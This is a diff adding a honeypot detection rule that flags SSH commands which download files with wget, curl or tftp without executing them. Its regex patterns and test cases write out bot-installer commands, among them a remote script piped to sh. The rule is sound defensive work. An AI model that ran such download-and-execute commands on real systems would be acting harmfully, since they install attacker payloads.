@@ -1,0 +1,33 @@
+title: Remote file download with wget/curl/tftp in an SSH session
+id: 1243b161-7c07-4495-9762-93410b828daf
+status: stable
+description: >
+  A command fetches a file from a URL (or with tftp -g / ftpget) without executing it in the same line -
+  the staging step of bot installers, which often run the payload in a later command or fall back to
+  another transfer method when the download fails. Download-and-execute in one line is covered by
+  "Download and execute a payload in an SSH session".
+author: obscura
+date: 2026-11-29
+logsource: {product: obscura, service: ssh, category: command}
+detection:
+  download:
+    - command|re: '\b(wget|curl)\b[^\n]{0,200}\b(https?|ftp)://'
+    - command|re: '\btftp\b[^\n]{0,100}\s-[a-z]*g'
+    - command|re: '\bftpget\s'
+  execute:
+    - command|re: '\|\s*(ba|da)?sh\b'
+    - command|contains: 'chmod +x'
+    - command|contains: 'chmod 777'
+  condition: download and not execute
+falsepositives:
+  - none expected on a honeypot
+level: medium
+tags: [attack.command_and_control, attack.t1105]
+tests:
+  match:
+    - {proto: ssh, event: command, command: 'cd /tmp;rm -f amd64;wget -t 1 http://203.0.113.10:8080/s/amd64'}
+    - {proto: ssh, event: command, command: 'cd /tmp;curl -O --connect-timeout 10 http://203.0.113.10:8080/s/amd64'}
+    - {proto: ssh, event: command, command: 'tftp -g -r mips 203.0.113.10'}
+  nomatch:
+    - {proto: ssh, event: command, command: 'curl -s http://203.0.113.10/i.sh | sh'}
+    - {proto: ssh, event: command, command: 'wget --version'}
